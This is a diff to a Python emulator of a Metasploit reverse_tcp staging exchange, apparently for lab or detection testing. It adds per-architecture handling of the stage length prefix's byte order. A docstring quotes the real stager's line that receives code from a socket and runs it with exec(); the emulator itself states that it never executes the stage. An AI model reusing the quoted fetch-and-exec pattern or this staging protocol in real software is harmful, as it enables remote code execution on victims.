@@ -12,6 +12,11 @@ then executes them with exec():
     while len(d)<l: d+=s.recv(l-len(d))
     exec(d,{'s':s})
 
+The prefix byte order is set per architecture in the pinned source: the Python handler packs it
+big-endian (python/reverse_tcp.rb, pack("N"), read as '>I' above), while the Windows x86 handler
+packs it little-endian (lib/msf/core/payload/windows.rb, pack('V'), read natively by the x86
+block_recv stager). LENGTH_FORMAT below mirrors that per mode.
+
 This emulator reproduces the connect and the length-prefixed read so the staging exchange appears
 on the wire, but it DELIBERATELY DOES NOT exec the stage (references/safety.md rule 2): it records
 the bytes and exits. Nothing from the handler is ever executed.
@@ -25,6 +30,14 @@ import time
 HANDLER = os.environ.get("HANDLER_IP", "victim")
 PORT = int(os.environ.get("STAGE_PORT", "4444"))
 MODE = sys.argv[1] if len(sys.argv) > 1 else os.environ.get("MODE", "python-stage")
+
+# struct format of the 4-byte stage length prefix, per mode (Metasploit 4.15.0 source).
+LENGTH_FORMAT = {"python-stage": ">I", "windows-stage": "<I"}
+
+
+def stage_length(mode, header):
+    """Decode the 4-byte length prefix the handler sent for this mode."""
+    return struct.unpack(LENGTH_FORMAT[mode], header)[0]
 
 
 def connect():
@@ -51,13 +64,13 @@ def main():
         s.close()
         print("benign mode: ordinary request/response, %d bytes, no stage read" % len(data))
         return 0
-    # Read the 4-byte big-endian stage length, then the stage. Do NOT exec it.
+    # Read the 4-byte stage length (byte order per mode), then the stage. Do NOT exec it.
     header = s.recv(4)
     if len(header) < 4:
         print("handler sent no length prefix", file=sys.stderr)
         s.close()
         return 1
-    length = struct.unpack(">I", header)[0]
+    length = stage_length(MODE, header)
     stage = b""
     while len(stage) < length:
         chunk = s.recv(length - len(stage))
